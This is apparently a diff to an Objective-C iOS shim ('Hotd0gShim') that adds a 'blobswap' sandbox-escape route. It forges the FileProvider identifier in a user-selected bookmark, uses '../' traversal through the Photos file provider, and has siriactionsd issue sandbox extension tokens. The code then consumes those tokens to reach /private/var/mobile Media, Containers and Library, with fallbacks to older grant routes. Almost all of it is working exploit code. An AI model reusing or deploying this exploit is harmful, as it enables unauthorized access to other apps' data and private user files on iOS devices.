@@ -25,6 +25,7 @@
 */
 
 #import "Hotd0gShim.h"
+#import "bookmark.h"
 
 #import <dirent.h>
 #import <dlfcn.h>
@@ -34,6 +35,7 @@
 #import <limits.h>
 #import <stdarg.h>
 #import <stdatomic.h>
+#import <stdlib.h>
 #import <string.h>
 #import <sys/mount.h>
 #import <sys/stat.h>
@@ -83,6 +85,21 @@ static NSString *ErrnoDetail(int code) {
 static NSString *NormalizedPrivatePath(NSString *path) {
     if (!path.length) return @"";
     return [path hasPrefix:@"/var/"] ? [@"/private" stringByAppendingString:path] : path;
+}
+
+#pragma mark - blobswap carrier
+
+/// The carrier bookmark the blobswap route forges. It comes from a folder the
+/// user picked under "On My iPhone"; its FileProvider identifier (fpid) is
+/// rewritten for each target and resolved by siriactionsd.
+static NSData *gCarrier = nil;
+
+void hd_set_carrier(NSData *bookmark) {
+    gCarrier = [bookmark copy];
+}
+
+BOOL hd_has_carrier(void) {
+    return gCarrier.length > 0;
 }
 
 #pragma mark - code signature
@@ -661,6 +678,148 @@ static int64_t ConsumeScope(NSData *scope) {
     return sandbox_extension_consume((const char *)token.bytes);
 }
 
+#pragma mark - blobswap grant
+
+/// Translates an absolute target into the relative item the Photos file
+/// provider resolves. blobswap uses the same `../` walks for Media and
+/// Containers; Library is one level further out, next to Media.
+static NSString *BSRelativePath(NSString *target) {
+    NSString *media = @"/private/var/mobile/Media";
+    NSString *containers = @"/private/var/mobile/Containers";
+    NSString *library = @"/private/var/mobile/Library";
+
+    if ([target isEqualToString:media] ||
+        [target hasPrefix:[media stringByAppendingString:@"/"]]) {
+        NSString *tail = target.length > media.length
+            ? [target substringFromIndex:media.length] : @"";
+        return [@"../../../../../Media" stringByAppendingString:tail];
+    }
+    if ([target hasPrefix:[containers stringByAppendingString:@"/"]]) {
+        return [@"../../../../"
+            stringByAppendingString:[target substringFromIndex:containers.length + 1]];
+    }
+    if ([target isEqualToString:library] ||
+        [target hasPrefix:[library stringByAppendingString:@"/"]]) {
+        NSString *tail = target.length > library.length
+            ? [target substringFromIndex:library.length] : @"";
+        return [@"../../../../../Library" stringByAppendingString:tail];
+    }
+    return nil;
+}
+
+/// Reads the FileProvider identifier (blob) out of the carrier bookmark's
+/// 0x2070 record, i.e. the second component of its `fp:/<blob>/...` string.
+static NSString *BSCarrierBlob(NSData *bookmark, NSString **outError) {
+    BOOL ok = YES;
+    uint32_t header = BMRead32(bookmark, 12, &ok);
+    uint32_t offset = BMKeyOffset(bookmark, header, 0x2070);
+    if (!ok || offset == UINT32_MAX) {
+        if (outError) *outError = @"the carrier has no FileProvider identifier";
+        return nil;
+    }
+
+    NSUInteger base = header + offset;
+    uint32_t length = BMRead32(bookmark, base, &ok);
+    if (!ok || base + 8 + length > bookmark.length) {
+        if (outError) *outError = @"the carrier's identifier record is invalid";
+        return nil;
+    }
+
+    NSString *identifier = [[NSString alloc]
+        initWithBytes:(const uint8_t *)bookmark.bytes + base + 8
+               length:length
+             encoding:NSUTF8StringEncoding];
+    NSArray<NSString *> *parts = [identifier componentsSeparatedByString:@"/"];
+    if (parts.count < 4 || !parts[1].length) {
+        if (outError) *outError = @"unexpected carrier identifier";
+        return nil;
+    }
+    return parts[1];
+}
+
+/// Public diagnostics for the carrier setup screen: is one set, and does it
+/// actually carry a FileProvider identifier we can forge?
+NSDictionary *hd_carrier_status(void) {
+    NSMutableDictionary *info = [NSMutableDictionary dictionary];
+    info[@"set"] = @(gCarrier.length > 0);
+    info[@"length"] = @(gCarrier.length);
+    if (!gCarrier.length) return info;
+
+    BOOL ok = YES;
+    uint32_t header = BMRead32(gCarrier, 12, &ok);
+    uint32_t offset = BMKeyOffset(gCarrier, header, 0x2070);
+    BOOL hasFpid = ok && offset != UINT32_MAX;
+    info[@"hasFpid"] = @(hasFpid);
+    if (hasFpid) {
+        NSData *record = BMRecordFor(gCarrier, 0x2070, NULL);
+        NSString *fpid = record
+            ? [[NSString alloc] initWithData:record encoding:NSUTF8StringEncoding] : nil;
+        info[@"fpid"] = fpid.length ? fpid : @"";
+    }
+    return info;
+}
+
+/// Forges the carrier's fpid to the Photos file provider and consumes the scope
+/// the daemon returns. Same shape as blobswap's `bs_grant`.
+static NSDictionary *hd_blobswap_grant(NSString *target) {
+    if (!gCarrier.length) {
+        return @{ @"ok": @NO, @"stage": @"carrier",
+                  @"detail": @"no carrier bookmark has been selected" };
+    }
+
+    NSString *relative = BSRelativePath(target);
+    if (!relative.length) {
+        return @{ @"ok": @NO, @"stage": @"path",
+                  @"detail": @"the target is outside Media, Containers, and Library" };
+    }
+
+    NSString *carrierError = nil;
+    NSString *blob = BSCarrierBlob(gCarrier, &carrierError);
+    if (!blob.length) {
+        return @{ @"ok": @NO, @"stage": @"carrier",
+                  @"detail": carrierError ?: @"the carrier is unusable" };
+    }
+
+    NSString *fpid = [NSString stringWithFormat:
+        @"fp:/%@/com.apple.mobileslideshow.PhotosFileProvider//%@", blob, relative];
+
+    uint8_t *forgedBytes = NULL;
+    size_t forgedLength = 0;
+    if (!bm_replace_fpid((const uint8_t *)gCarrier.bytes, gCarrier.length,
+                         fpid.UTF8String, &forgedBytes, &forgedLength)) {
+        return @{ @"ok": @NO, @"stage": @"forge",
+                  @"detail": @"could not forge the carrier bookmark" };
+    }
+    NSData *forged = [NSData dataWithBytes:forgedBytes length:forgedLength];
+    free(forgedBytes);
+
+    NSString *url = nil;
+    NSString *error = nil;
+    NSData *scope = nil;
+    if (!ResolveOnceTimeout(forged, &url, &scope, &error, 8)) {
+        if (ConnectionLost()) {
+            return @{ @"ok": @NO, @"stage": @"interrupted",
+                      @"detail": @"the XPC connection was interrupted" };
+        }
+        return @{ @"ok": @NO, @"stage": @"resolve",
+                  @"detail": error.length ? error : @"no scope token in the reply" };
+    }
+
+    int64_t handle = ConsumeScope(scope);
+    if (handle < 0) {
+        return @{ @"ok": @NO, @"stage": @"consume",
+                  @"detail": @"the sandbox extension could not be consumed" };
+    }
+
+    NSString *resolved = NormalizedPrivatePath(url);
+    L(@"grant(blobswap): %@ -> %@ (handle %lld, token %@)", target,
+      resolved.length ? resolved : @"?", handle, TokenClass(scope));
+    return @{ @"ok": @YES, @"stage": @"done",
+              @"path": resolved.length ? resolved : target,
+              @"handle": @(handle),
+              @"tokenClass": TokenClass(scope) };
+}
+
 static NSData *BookmarkFor(NSString *path, NSString **outError) {
     NSError *error = nil;
     NSData *bookmark = [[NSURL fileURLWithPath:path]
@@ -678,12 +837,11 @@ static NSData *BookmarkFor(NSString *path, NSString **outError) {
 
 static NSDictionary *hd_bookmark_grant(NSString *path);
 
-/// A carrier bookmark plus the two identifier components we must reuse: the
-/// prefix (ignored by the daemon but structurally required) and a real domain.
-static BOOL FPCarrier(NSData **outBookmark, NSString **outBlob, NSString **outDomain) {
+/// Legacy carrier: an iCloud Drive bookmark. Kept only as a convenience for
+/// devices where iCloud Drive exists; the user-selected On My iPhone carrier in
+/// `gCarrier` always wins because many devices have no iCloud Drive at all.
+static NSData *LegacyFPCarrier(NSString **outError) {
     static NSData *carrier = nil;
-    static NSString *blob = nil;
-    static NSString *domain = nil;
     static dispatch_once_t once;
     dispatch_once(&once, ^{
         NSString *cloudDocs = @"/private/var/mobile/Library/Mobile Documents/com~apple~CloudDocs";
@@ -692,27 +850,48 @@ static BOOL FPCarrier(NSData **outBookmark, NSString **outBlob, NSString **outDo
         if (!bookmark.length) {
             // Some builds hide the iCloud path until the process holds an
             // extension for the parent folder.
-            L(@"carrier: bookmark failed (%@), granting the parent first", error ?: @"unknown");
+            L(@"carrier: iCloud bookmark failed (%@), granting the parent first", error ?: @"unknown");
             hd_bookmark_grant(@"/private/var/mobile/Library/Mobile Documents");
             bookmark = BookmarkFor(cloudDocs, &error);
         }
-        NSData *record = BMRecordFor(bookmark, 0x2070, NULL);
-        NSString *fpid = record ? [[NSString alloc] initWithData:record encoding:NSUTF8StringEncoding] : nil;
-        NSArray *parts = [fpid componentsSeparatedByString:@"/"];
-        if (parts.count >= 4) {
+        if (bookmark.length) {
             carrier = bookmark;
-            blob = parts[1];
-            domain = parts[3];
-            L(@"carrier: ready (%lu bytes, blob %lu chars)",
-              (unsigned long)bookmark.length, (unsigned long)blob.length);
+            L(@"carrier: using the legacy iCloud bookmark (%lu bytes)",
+              (unsigned long)bookmark.length);
         } else {
-            L(@"carrier: no usable file-provider identifier (%@)", error ?: @"missing key 0x2070");
+            L(@"carrier: no iCloud bookmark (%@)", error ?: @"unknown");
         }
     });
-    if (!carrier) return NO;
-    if (outBookmark) *outBookmark = carrier;
-    if (outBlob) *outBlob = blob;
-    if (outDomain) *outDomain = domain;
+    if (!carrier && outError) *outError = @"no iCloud carrier is available";
+    return carrier;
+}
+
+/// A carrier bookmark plus the identifier components we must reuse: the blob is
+/// required; the domain is used by the plain LocalStorage route.
+static BOOL FPCarrier(NSData **outBookmark, NSString **outBlob, NSString **outDomain,
+                      NSString **outError) {
+    NSString *legacyError = nil;
+    NSData *bookmark = gCarrier.length ? gCarrier : LegacyFPCarrier(&legacyError);
+    if (!bookmark.length) {
+        if (outError) *outError = legacyError ?: @"no carrier bookmark is available";
+        return NO;
+    }
+
+    NSData *record = BMRecordFor(bookmark, 0x2070, NULL);
+    NSString *fpid = record ? [[NSString alloc] initWithData:record encoding:NSUTF8StringEncoding] : nil;
+    NSArray *parts = [fpid componentsSeparatedByString:@"/"];
+    if (parts.count < 4) {
+        if (outError) {
+            *outError = gCarrier.length
+                ? @"the selected folder has no FileProvider identifier; pick a folder under On My iPhone"
+                : @"the iCloud carrier has no FileProvider identifier";
+        }
+        return NO;
+    }
+
+    if (outBookmark) *outBookmark = bookmark;
+    if (outBlob) *outBlob = parts[1];
+    if (outDomain) *outDomain = parts[3];
     return YES;
 }
 
@@ -721,9 +900,10 @@ static NSDictionary *ProbeProviderDomain(NSString *provider, NSString *domainOve
     NSData *carrier = nil;
     NSString *blob = nil;
     NSString *domain = nil;
-    if (!FPCarrier(&carrier, &blob, &domain)) {
+    NSString *carrierError = nil;
+    if (!FPCarrier(&carrier, &blob, &domain, &carrierError)) {
         return @{ @"ok": @NO, @"stage": @"carrier",
-                  @"detail": @"could not build the carrier bookmark" };
+                  @"detail": carrierError ?: @"could not build the carrier bookmark" };
     }
     if (domainOverride != nil) domain = domainOverride;
 
@@ -937,11 +1117,42 @@ NSDictionary *hd_grant_path(NSString *path) {
 
     NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
     L(@"grant: %@", canonical);
+
+    // blobswap first: the carrier's FileProvider identifier is forged to reach
+    // Media, Containers, and Library. If the daemon refuses that route, keep
+    // going on hotd0g's LocalStorage/bookmark routes so no tool regresses.
+    NSDictionary *blobswapFailure = nil;
+    if (hd_has_carrier() && BSRelativePath(canonical) != nil) {
+        NSDictionary *blobswap = hd_blobswap_grant(canonical);
+        if ([blobswap[@"ok"] boolValue]) return blobswap;
+        blobswapFailure = blobswap;
+        L(@"blobswap grant failed at %@ (%@); falling back to hotd0g",
+          blobswap[@"stage"], blobswap[@"detail"]);
+        // A failed resolve can invalidate the connection; reconnect so the
+        // hotd0g fallback is not doomed by the previous attempt.
+        if (ConnectionLost()) {
+            NSDictionary *reconnected = hd_connect();
+            if (![reconnected[@"ok"] boolValue]) return reconnected;
+        }
+    }
+
+    NSDictionary *legacy = nil;
     if ([canonical isEqualToString:@"/private/var/mobile/Library"] ||
         [canonical hasPrefix:@"/private/var/mobile/Library/"]) {
-        return hd_fid_grant(canonical);
+        legacy = hd_fid_grant(canonical);
+    } else {
+        legacy = hd_bookmark_grant(canonical);
     }
-    return hd_bookmark_grant(canonical);
+    if ([legacy[@"ok"] boolValue] || !blobswapFailure) return legacy;
+
+    // Report both failures: "could not build the carrier bookmark" alone hides
+    // why the selected carrier was rejected.
+    return @{ @"ok": @NO, @"stage": @"grant",
+              @"detail": [NSString stringWithFormat:@"blobswap: %@; hotd0g: %@",
+                          blobswapFailure[@"detail"] ?: @"failed",
+                          legacy[@"detail"] ?: @"failed"],
+              @"blobswapStage": blobswapFailure[@"stage"] ?: @"",
+              @"legacyStage": legacy[@"stage"] ?: @"" };
 }
 
 #pragma mark - grant cache
